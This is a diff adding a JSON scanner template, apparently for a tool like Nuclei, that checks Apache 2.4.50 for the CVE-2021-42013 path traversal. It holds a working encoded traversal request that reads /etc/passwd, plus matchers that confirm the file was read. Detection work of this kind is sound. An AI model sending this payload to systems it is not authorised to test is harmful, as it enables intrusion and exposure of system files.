@@ -1,0 +1,24 @@
+{
+  "id": "apache-2450-path-traversal",
+  "type": "http",
+  "info": {
+    "name": "Apache 2.4.50 Path Traversal / RCE",
+    "severity": "critical",
+    "type": "cve",
+    "cve": "CVE-2021-42013",
+    "description": "Bypass do fix do CVE-2021-41773 no Apache 2.4.50.",
+    "reference": ["https://nvd.nist.gov/vuln/detail/CVE-2021-42013"],
+    "tags": ["cve", "apache", "lfi", "rce"]
+  },
+  "requests": [
+    {
+      "method": "GET",
+      "path": "/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd",
+      "matchers_condition": "and",
+      "matchers": [
+        {"type": "status", "status": [200]},
+        {"type": "regex", "part": "body", "regex": ["root:.*:0:0:"]}
+      ]
+    }
+  ]
+}
